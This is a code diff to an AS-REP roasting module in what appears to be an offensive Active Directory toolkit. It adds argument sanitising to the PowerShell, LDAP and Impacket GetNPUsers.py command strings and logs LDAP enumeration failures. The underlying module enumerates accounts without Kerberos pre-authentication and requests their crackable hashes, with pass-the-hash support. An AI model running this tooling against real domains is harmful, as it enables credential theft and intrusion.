@@ -68,6 +68,7 @@ from winxploit.core.module_result import (
     CredentialInfo,
     ModuleResult,
 )
+from winxploit.utils.locale import sanitize_command_arg
 
 # ---------------------------------------------------------------------------
 # Constants
@@ -617,10 +618,11 @@ class ASREPRoastModule(BaseModule):
     async def _check_port(self, session: Any, host: str, port: int) -> bool:
         """Return ``True`` if *host*:*port* is reachable."""
         try:
+            safe_host = sanitize_command_arg(host)
             stdout, _, rc = await self._exec(
                 session,
                 f"powershell -NoProfile -Command "
-                f"\"(Test-NetConnection -ComputerName {host} -Port {port} "
+                f"\"(Test-NetConnection -ComputerName {safe_host} -Port {port} "
                 f"-WarningAction SilentlyContinue).TcpTestSucceeded\"",
             )
             return rc == 0 and stdout.strip().lower() == "true"
@@ -681,14 +683,19 @@ class ASREPRoastModule(BaseModule):
         ``source`` keys.
         """
         base_dn = self._domain_to_base_dn(domain)
+        safe_rhost = sanitize_command_arg(rhost)
+        safe_domain = sanitize_command_arg(domain)
+        safe_username = sanitize_command_arg(username)
+        safe_password = sanitize_command_arg(password or "").replace("'", "\\'")
+        safe_base_dn = sanitize_command_arg(base_dn)
 
         script = (
             f"python3 -c \"\n"
             f"import ldap3, json, sys\n"
-            f"s = ldap3.Server('{rhost}', port={ldap_port}, get_info=ldap3.ALL)\n"
-            f"c = ldap3.Connection(s, user='{domain}\\\\{username}', "
-            f"password='{password or ''}', auto_bind=True)\n"
-            f"c.search('{base_dn}', '{_LDAP_ASREP_FILTER}', "
+            f"s = ldap3.Server('{safe_rhost}', port={ldap_port}, get_info=ldap3.ALL)\n"
+            f"c = ldap3.Connection(s, user='{safe_domain}\\\\{safe_username}', "
+            f"password='{safe_password}', auto_bind=True)\n"
+            f"c.search('{safe_base_dn}', '{_LDAP_ASREP_FILTER}', "
             f"attributes=['sAMAccountName','userAccountControl','pwdLastSet',"
             f"'memberOf','description'])\n"
             f"results = []\n"
@@ -711,8 +718,11 @@ class ASREPRoastModule(BaseModule):
             if rc == 0 and stdout.strip():
                 import json
                 return json.loads(stdout.strip())
-        except Exception:
-            pass
+        except Exception as exc:
+            import logging
+            logging.getLogger(__name__).debug(
+                "AS-REP LDAP enumeration failed: %s", exc
+            )
 
         return []
 
@@ -961,17 +971,24 @@ class ASREPRoastModule(BaseModule):
         no_pass: bool = False,
     ) -> str:
         """Build the Impacket ``GetNPUsers.py`` command string."""
-        if username and password:
-            auth = f"{domain}/{username}:{password}"
-        elif username:
-            auth = f"{domain}/{username}"
-        else:
-            auth = f"{domain}/"
+        safe_domain = sanitize_command_arg(domain)
+        safe_rhost = sanitize_command_arg(rhost)
 
-        parts = ["GetNPUsers.py", auth, f"-dc-ip {rhost}"]
+        if username and password:
+            safe_user = sanitize_command_arg(username)
+            safe_pw = sanitize_command_arg(password)
+            auth = f"{safe_domain}/{safe_user}:{safe_pw}"
+        elif username:
+            safe_user = sanitize_command_arg(username)
+            auth = f"{safe_domain}/{safe_user}"
+        else:
+            auth = f"{safe_domain}/"
+
+        parts = ["GetNPUsers.py", auth, f"-dc-ip {safe_rhost}"]
 
         if ntlm_hash:
-            parts.append(f"-hashes {self._normalize_ntlm_hash(ntlm_hash)}")
+            safe_hash = sanitize_command_arg(ntlm_hash)
+            parts.append(f"-hashes {self._normalize_ntlm_hash(safe_hash)}")
 
         if no_pass and not password and not ntlm_hash:
             parts.append("-no-pass")
@@ -980,9 +997,10 @@ class ASREPRoastModule(BaseModule):
             parts.append("-request")
 
         if target_user:
+            safe_target = sanitize_command_arg(target_user)
             parts.append("-usersfile /dev/null")
             # Insert the target user directly in the auth string
-            parts[1] = f"{domain}/{target_user}"
+            parts[1] = f"{safe_domain}/{safe_target}"
             if not password and not ntlm_hash:
                 parts.append("-no-pass")
 
